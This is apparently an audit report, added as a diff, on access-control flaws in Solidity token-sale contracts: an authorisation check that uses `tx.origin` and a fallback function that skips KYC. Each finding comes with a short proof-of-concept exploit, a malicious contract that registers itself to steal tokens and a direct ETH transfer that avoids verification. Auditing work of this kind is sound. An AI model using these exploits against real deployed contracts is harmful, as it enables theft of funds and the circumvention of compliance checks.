@@ -1,0 +1,54 @@
+Based on my analysis of the smart contracts, I've identified the following access control issues:
+
+## Issue 1: `addMeByRC` uses `tx.origin` for authorization
+
+**Function:** `addMeByRC` (TokenSale contract)
+**Line:** `require(tx.origin == owner);`
+
+**Reason:** The function uses `tx.origin` instead of `msg.sender` for the authorization check. `tx.origin` represents the original EOA that initiated the transaction, not the immediate caller. This allows a phishing attack where if the contract owner is tricked into calling a malicious contract, that malicious contract can call `addMeByRC` and pass the check since `tx.origin` would still be the owner. This would register the malicious contract as an authorized RC, giving it the ability to call `claim` and `buyFromRC`.
+
+**Proof of Concept:**
+```solidity
+contract MaliciousContract {
+    TokenSale tokenSale;
+    
+    function attack(TokenSale _tokenSale) external {
+        tokenSale = _tokenSale;
+        // When the owner calls this function, tx.origin == owner
+        tokenSale.addMeByRC(); // This will succeed because tx.origin is the owner
+    }
+}
+
+// Attacker tricks the TokenSale owner into calling MaliciousContract.attack()
+// The malicious contract becomes an authorized RC and can now call claim() to steal tokens
+```
+
+## Issue 2: RC/RCpro fallback function bypasses KYC verification
+
+**Function:** Fallback function `()` in RC and RCpro contracts
+
+**Reason:** The fallback function directly calls `takeEther(msg.sender)` during the sale period, which allows anyone to purchase tokens without going through the KYC verification process. The KYC verification is only enforced through `buyTokens` and `buyTokensFor` functions which call `buyImplementation` that verifies the KYC signature. By sending ETH directly to the contract, users completely bypass the KYC requirement.
+
+**Proof of Concept:**
+```solidity
+// Normal KYC path (requires valid signature):
+// buyTokens(buyerId, maxAmount, v, r, s) -> buyImplementation() -> verifies KYC signature -> releaseTokensTo() -> takeEther() + giveToken()
+
+// Bypass path (no KYC needed):
+// Just send ETH to the RC contract directly
+// Fallback function -> takeEther(msg.sender) -> tokens purchased without KYC
+
+// Attacker simply sends ETH to the RC contract address:
+(function() {
+    // Send ETH directly to RC contract - bypasses KYC completely
+    web3.eth.sendTransaction({from: attacker, to: rcAddress, value: web3.toWei(1, 'ether')});
+    // Tokens are purchased without any KYC verification
+})();
+```
+
+## Summary
+
+| # | Function | Contract | Line | Issue |
+|---|----------|----------|------|-------|
+| 1 | `addMeByRC` | TokenSale | `require(tx.origin == owner)` | Uses `tx.origin` instead of `msg.sender`, enabling phishing attacks to register unauthorized RC contracts |
+| 2 | `()` (fallback) | RC/RCpro | `takeEther(msg.sender)` | Allows direct token purchases without KYC verification, completely bypassing the signature check in `buyImplementation` |
